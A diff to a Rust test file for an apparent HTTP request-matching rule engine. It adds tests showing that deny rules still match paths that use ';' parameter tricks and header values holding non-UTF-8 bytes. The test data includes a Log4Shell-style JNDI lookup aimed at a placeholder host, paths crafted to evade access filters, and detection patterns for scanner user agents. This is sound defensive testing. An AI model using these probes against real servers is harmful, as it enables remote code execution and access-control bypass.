@@ -95,6 +95,21 @@ impl Req {
         };
         self.eval_with(matcher, data, &state)
     }
+    fn eval_view(&self, matcher: &Matcher, data: &Data, view: &str) -> bool {
+        let state = EvalState {
+            client_ip: self.peer,
+            vars: BTreeMap::new(),
+        };
+        let facts = RequestFacts {
+            method: &self.method,
+            host: &self.host,
+            path: &self.path,
+            query: self.query.as_deref(),
+            headers: &self.headers,
+            peer_ip: self.peer,
+        };
+        matcher.matches_view(view, &facts, &state, data)
+    }
     fn eval_with(&self, matcher: &Matcher, data: &Data, state: &EvalState) -> bool {
         let facts = RequestFacts {
             method: &self.method,
@@ -218,8 +233,9 @@ fn header_exact_regex_present_and_multivalue() {
     assert!(r.eval(&present, &d));
     let absent = compile(r#"header = { name = "X-Z", present = false }"#, &d).unwrap();
     assert!(r.eval(&absent, &d));
+    // Values are matched as bytes, so one that is not UTF-8 is still seen.
     let bin = compile(r#"header = { name = "X-Bin", regex = "" }"#, &d).unwrap();
-    assert!(!r.eval(&bin, &d));
+    assert!(r.eval(&bin, &d));
 }
 
 #[test]
@@ -625,4 +641,237 @@ fn empty_bot_list_is_an_error() {
     };
     let e = compile_data(&cfg, &ds).expect_err("an empty bot_list must not compile");
     assert!(e[0].message.contains("no tokens"), "{e:?}");
+}
+
+/// One view per evaluation: `matches` reads the path as received, `matches_view` the
+/// view it is given. The policy compares the two (see `tests/eval.rs`).
+#[test]
+fn path_matchers_read_one_view_per_evaluation() {
+    let d = Data::default();
+    let prefix = compile(r#"path = { prefix = "/manager/" }"#, &d).unwrap();
+    let exact = compile(r#"path = "/actuator/env""#, &d).unwrap();
+    let regex = compile(r#"path = { regex = "^/manager/html$" }"#, &d).unwrap();
+    let not = compile(r#"not = { path = { prefix = "/manager/" } }"#, &d).unwrap();
+    for p in ["/manager;x/html", "/manager;/html", "/manager;x;y/html"] {
+        let r = Req::new("GET", p);
+        let u = r.path.unparamed().unwrap();
+        assert_eq!(u, "/manager/html", "{p}");
+        assert!(!r.eval(&prefix, &d), "prefix {p} as received");
+        assert!(r.eval_view(&prefix, &d, u), "prefix {p} unparamed");
+        assert!(!r.eval(&regex, &d), "regex {p} as received");
+        assert!(r.eval_view(&regex, &d, u), "regex {p} unparamed");
+        assert!(r.eval(&not, &d), "not {p} as received");
+        assert!(!r.eval_view(&not, &d, u), "not {p} unparamed");
+    }
+    for p in ["/actuator/env;", "/actuator/env;x=1", "/actuator;a;b/env;c"] {
+        let r = Req::new("GET", p);
+        assert!(!r.eval(&exact, &d), "exact {p}");
+        assert!(r.eval_view(&exact, &d, r.path.unparamed().unwrap()), "{p}");
+    }
+    // The as-received view keeps `;`, so a rule written with one still matches it.
+    let with_param = compile(r#"path = { prefix = "/a;v=1/" }"#, &d).unwrap();
+    assert!(Req::new("GET", "/a;v=1/b").eval(&with_param, &d));
+    let rx = compile(r#"path = { regex = ";jsessionid=" }"#, &d).unwrap();
+    assert!(Req::new("GET", "/a;jsessionid=1/b").eval(&rx, &d));
+    // Without `;` there is one view.
+    let r = Req::new("GET", "/manager/html");
+    assert!(r.path.unparamed().is_none());
+    assert!(r.eval(&prefix, &d) && !r.eval(&not, &d));
+}
+
+/// A non-UTF-8 byte must not hide a header value from a deny rule.
+#[test]
+fn header_with_non_utf8_byte_still_matches() {
+    let d = Data::default();
+    let mut r = Req::new("GET", "/");
+    r.headers.insert(
+        "user-agent",
+        HeaderValue::from_bytes(b"SQLMap/1.0 \xff").unwrap(),
+    );
+    let contains = compile(
+        r#"header = { name = "User-Agent", contains = "sqlmap" }"#,
+        &d,
+    )
+    .unwrap();
+    assert!(r.eval(&contains, &d));
+    let any = compile(
+        r#"header = { name = "User-Agent", contains_any = ["nikto", "SQLMAP"] }"#,
+        &d,
+    )
+    .unwrap();
+    assert!(r.eval(&any, &d));
+    let rx = compile(
+        r#"header = { name = "User-Agent", regex = "^SQLMap/" }"#,
+        &d,
+    )
+    .unwrap();
+    assert!(r.eval(&rx, &d));
+    let rx_i = compile(
+        r#"header = { name = "User-Agent", regex = "(?i)sqlmap" }"#,
+        &d,
+    )
+    .unwrap();
+    assert!(r.eval(&rx_i, &d));
+    // `not` of a matching header is false, so a negated allow cannot be dodged either.
+    let not = compile(
+        r#"not = { header = { name = "User-Agent", contains = "sqlmap" } }"#,
+        &d,
+    )
+    .unwrap();
+    assert!(!r.eval(&not, &d));
+
+    // Exact compares every byte, with case.
+    r.headers
+        .insert("x-a", HeaderValue::from_bytes(b"tok\xfe").unwrap());
+    r.headers.append("x-a", HeaderValue::from_static("tok"));
+    let exact = compile(r#"header = { name = "X-A", exact = "tok" }"#, &d).unwrap();
+    assert!(r.eval(&exact, &d));
+    r.headers
+        .insert("x-a", HeaderValue::from_bytes(b"tok\xfe").unwrap());
+    assert!(!r.eval(&exact, &d));
+}
+
+#[test]
+fn header_byte_matching_folds_ascii_case_only() {
+    let d = Data::default();
+    let mut r = Req::new("GET", "/");
+    // 0xC9 is not an ASCII letter: it is never folded to 0xE9.
+    r.headers
+        .insert("x-a", HeaderValue::from_bytes(b"ABC\xc9").unwrap());
+    let c = compile(r#"header = { name = "X-A", contains = "abc" }"#, &d).unwrap();
+    assert!(r.eval(&c, &d));
+    let rx = compile(r#"header = { name = "X-A", regex = "^ABC" }"#, &d).unwrap();
+    assert!(r.eval(&rx, &d));
+    // A value that is not UTF-8 is also tested with each invalid byte as U+FFFD, so
+    // `.` covers it even though Unicode-mode `.` never matches a lone invalid byte.
+    let dot = compile(r#"header = { name = "X-A", regex = "^ABC.$" }"#, &d).unwrap();
+    assert!(r.eval(&dot, &d));
+    let any_byte = compile(r#"header = { name = "X-A", regex = "^ABC(?-u:.)$" }"#, &d).unwrap();
+    assert!(r.eval(&any_byte, &d));
+    r.headers
+        .insert("x-a", HeaderValue::from_bytes("ABCé".as_bytes()).unwrap());
+    assert!(r.eval(&dot, &d));
+    let word = compile(r#"header = { name = "X-A", regex = "^\\w+$" }"#, &d).unwrap();
+    assert!(r.eval(&word, &d));
+}
+
+#[test]
+fn header_regex_keeps_compile_limits() {
+    let d = Data::default();
+    let long = format!(
+        r#"header = {{ name = "X-A", regex = "{}" }}"#,
+        "a".repeat(1025)
+    );
+    let errs = compile(&long, &d).unwrap_err();
+    assert!(errs[0].message.contains("1024"), "{}", errs[0].message);
+    assert!(errs[0].message.contains("test rule"));
+    let ok = format!(
+        r#"header = {{ name = "X-A", regex = "{}" }}"#,
+        "a".repeat(1024)
+    );
+    assert!(compile(&ok, &d).is_ok());
+    // The compiled size limit applies as for path regexes.
+    let big = r#"header = { name = "X-A", regex = "\\w{1000}\\w{1000}\\w{1000}" }"#;
+    let errs = compile(big, &d).unwrap_err();
+    assert!(errs[0].message.contains("bad regex"), "{}", errs[0].message);
+    let big_path = r#"path = { regex = "\\w{1000}\\w{1000}\\w{1000}" }"#;
+    assert!(compile(big_path, &d).is_err());
+    let bad = compile(r#"header = { name = "X-A", regex = "(" }"#, &d).unwrap_err();
+    assert!(bad[0].message.contains("bad regex"), "{}", bad[0].message);
+}
+
+#[test]
+fn header_empty_needle_matches_any_value() {
+    let d = Data::default();
+    let mut r = Req::new("GET", "/");
+    r.headers
+        .insert("x-a", HeaderValue::from_bytes(b"\xff").unwrap());
+    let c = compile(r#"header = { name = "X-A", contains = "" }"#, &d).unwrap();
+    assert!(r.eval(&c, &d));
+    let ca = compile(r#"header = { name = "X-A", contains_any = [""] }"#, &d).unwrap();
+    assert!(r.eval(&ca, &d));
+    r.headers.insert("x-a", HeaderValue::from_static(""));
+    assert!(r.eval(&c, &d));
+    let e = compile(r#"header = { name = "X-A", exact = "" }"#, &d).unwrap();
+    assert!(r.eval(&e, &d));
+}
+
+/// Log4Shell-style probe with one invalid byte inside the part `.*` must cover.
+#[test]
+fn header_regex_dot_spans_an_invalid_byte() {
+    let d = Data::default();
+    let mut r = Req::new("GET", "/");
+    r.headers.insert(
+        "x-api-version",
+        HeaderValue::from_bytes(b"${jndi:ldap://evil.example/a\xff}").unwrap(),
+    );
+    let jndi = compile(
+        r#"header = { name = "X-Api-Version", regex = '\$\{jndi:.*\}' }"#,
+        &d,
+    )
+    .unwrap();
+    assert!(r.eval(&jndi, &d));
+    for rx in [r#"[^}]+\}$"#, r#"jndi:\S+$"#, r#"/a\D\}$"#] {
+        let m = compile(
+            &format!(r#"header = {{ name = "X-Api-Version", regex = '{rx}' }}"#),
+            &d,
+        )
+        .unwrap();
+        assert!(r.eval(&m, &d), "{rx}");
+    }
+    let not = compile(
+        r#"not = { header = { name = "X-Api-Version", regex = '\$\{jndi:.*\}' } }"#,
+        &d,
+    )
+    .unwrap();
+    assert!(!r.eval(&not, &d));
+    // A UTF-8 value is tested once, as before.
+    r.headers.insert(
+        "x-api-version",
+        HeaderValue::from_static("${jndi:ldap://evil.example/a}"),
+    );
+    assert!(r.eval(&jndi, &d));
+}
+
+#[test]
+fn header_substring_search_edges() {
+    let d = Data::default();
+    let mut r = Req::new("GET", "/");
+    let long_needle = format!("{}b", "a".repeat(1000));
+    let c = compile(
+        &format!(r#"header = {{ name = "X-A", contains = "{long_needle}" }}"#),
+        &d,
+    )
+    .unwrap();
+    // A long run of the needle's prefix with no match, then the needle at the very end.
+    let mut v = vec![b'a'; 64 * 1024];
+    r.headers
+        .insert("x-a", HeaderValue::from_bytes(&v).unwrap());
+    assert!(!r.eval(&c, &d));
+    v.push(b'B');
+    r.headers
+        .insert("x-a", HeaderValue::from_bytes(&v).unwrap());
+    assert!(
+        r.eval(&c, &d),
+        "needle at the end, matched ignoring ASCII case"
+    );
+    v.push(0xff);
+    r.headers
+        .insert("x-a", HeaderValue::from_bytes(&v).unwrap());
+    assert!(r.eval(&c, &d), "an invalid byte after the needle");
+    v.truncate(v.len() - 2);
+    v.push(0xff);
+    v.push(b'b');
+    r.headers
+        .insert("x-a", HeaderValue::from_bytes(&v).unwrap());
+    assert!(!r.eval(&c, &d), "an invalid byte inside the needle");
+    // A needle longer than the value.
+    r.headers.insert("x-a", HeaderValue::from_static("ab"));
+    assert!(!r.eval(&c, &d));
+    let any = compile(
+        r#"header = { name = "X-A", contains_any = ["abc", "B"] }"#,
+        &d,
+    )
+    .unwrap();
+    assert!(r.eval(&any, &d));
 }
